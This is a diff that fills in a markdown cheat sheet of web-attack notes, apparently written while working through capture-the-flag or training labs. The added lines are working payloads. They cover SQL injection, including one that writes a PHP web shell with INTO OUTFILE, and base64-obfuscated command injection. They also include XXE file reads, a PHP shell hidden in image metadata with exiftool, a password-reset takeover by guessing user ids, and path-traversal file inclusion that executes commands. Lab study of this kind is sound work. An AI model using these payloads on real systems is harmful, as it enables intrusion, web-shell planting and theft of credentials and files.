@@ -81,19 +81,31 @@ if (isset($_GET['c'])) {
 
 ### SQLi 
 
-
+```sql
+admin' or '1'='1'-- -
+' UNION SELECT 1,USER(),3,4,5-- -
+' UNION SELECT 1,2,TABLE_NAME,TABLE_SCHEMA from INFORMATION_SCHEMA.TABLES where table_schema=’chattr’-- -
+' UNION SELECT 1,2,Password,Username from chattr.Users-- -
+' UNION SELECT 1, grantee, privilege_type, 4 FROM information_schema.user_privileges-- -
+' UNION SELECT "",'<?php system($_REQUEST[0]); ?>', "", "", "" into outfile '/var/www/html/dashboard/shell.php'-- -
+' UNION SELECT 1,LOAD_FILE("/flag.txt"),3,4,5-- -
+```
 
 ---- 
 
 ### Command injection 
 
+In burp requests, encode commands eg `cat /flag.txt` in base64 and run: 
 
+`GET /index.php?to=A&from=B$($(base64%09-d<<<Y2F0IC9mbGFnLnR4dA==))` 
 
 ---- 
 
 ### File uploads 
 
-
+- When in doubt, try fuzzing allowed file extensions 
+- SVG allowed = `<!DOCTYPE svg [ <!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=index.php"> ]> <svg>&xxe;</svg>` to read source code and find uploads folder 
+- `exiftool -Comment='<?php system($_GET["cmd"]); ?>' real_image.jpg -o shell.phar.jpg` 
 
 ---- 
 
@@ -135,13 +147,21 @@ At OTP page force open /profile.php then use Burp to change *302 Found* => **200
 
 ### Web attacks 
 
-
+- Log in and browse around, discover that users use `/api.php/user/${uid}` = fuzz user ids (discover id 52) 
+- `GET /api.php/token/52` then `POST /reset.php?uid=52&token={{TOKEN}}&password=a` then log in 
+- Browse to Events page and discover that adding Events POSTs xml in body 
+- `<!DOCTYPE name [ <!ENTITY company SYSTEM "php://filter/convert.base64-encode/resource=/flag.php"> ]>` 
 
 ---- 
 
 ### File inclusion 
 
-
+- Browse around, discover that `/api/image.php?p=<md5_hash>` returns png with valid hash 
+- `ffuf -w SecLists/Fuzzing/LFI/LFI-Jhaddix.txt:FUZZ -u http://{{IP}}/api/image.php?p=FUZZ -fs 0` 
+- Valid file paths discovered = `....//....//....//....//etc/passwd` and so on 
+- `GET /api/image.php?p=php://filter/read=convert.base64-encode/resource=<FILE_PATH>` 
+- Contacts form source code shows app only checks '.' and '/', and md5 of shell.php = fc023fcacb27a7ad72d605c4e300b389 
+- `GET http://{{IP}}/contact.php?region=%252E%252E%252Fuploads%252Ffc023fcacb27a7ad72d605c4e300b389&cmd=ls+/` 
 
 ---- 
 
